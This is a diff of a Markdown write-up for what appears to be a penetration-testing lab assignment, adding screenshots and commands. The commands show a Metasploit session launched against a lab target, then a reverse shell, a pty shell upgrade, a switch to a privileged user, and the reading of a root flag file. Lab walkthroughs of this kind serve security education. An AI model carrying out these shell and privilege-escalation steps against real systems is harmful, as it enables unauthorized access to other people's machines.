@@ -128,7 +128,28 @@ set LHOST 10.0.99.40 (do ip a in another terminal window, user wg0 address)
 set LPORT 4444
 show options
 save
-exploit
 ```
-<img width="760" alt="Deliverable 2e" src="https://user-images.githubusercontent.com/60114072/204108079-ecd4170f-d95b-419b-bf89-a5472316422e.png">
+<img width="760" alt="Deliverable 2e" src="https://user-images.githubusercontent.com/60114072/204157202-fa95df29-667d-4987-b50e-d9c3a2aec9c5.png">
+```
+exploit
+getuid
+shell
+id
+pwd
+```
+<img width="460" alt="Deliverable 2f" src="https://user-images.githubusercontent.com/60114072/204157222-66dc230e-f1f6-4d68-9042-9bc547658764.png">
+```
+cat /etc/os-release
+```
+<img width="677" alt="Deliverable 2g" src="https://user-images.githubusercontent.com/60114072/204157401-1546a59a-0e62-4fbf-a0ed-fe9a3012d1f3.png">
 
+
+```
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+su firefart
+id
+cd /root
+ls
+cat root-flag.txt
+ls /home
+```
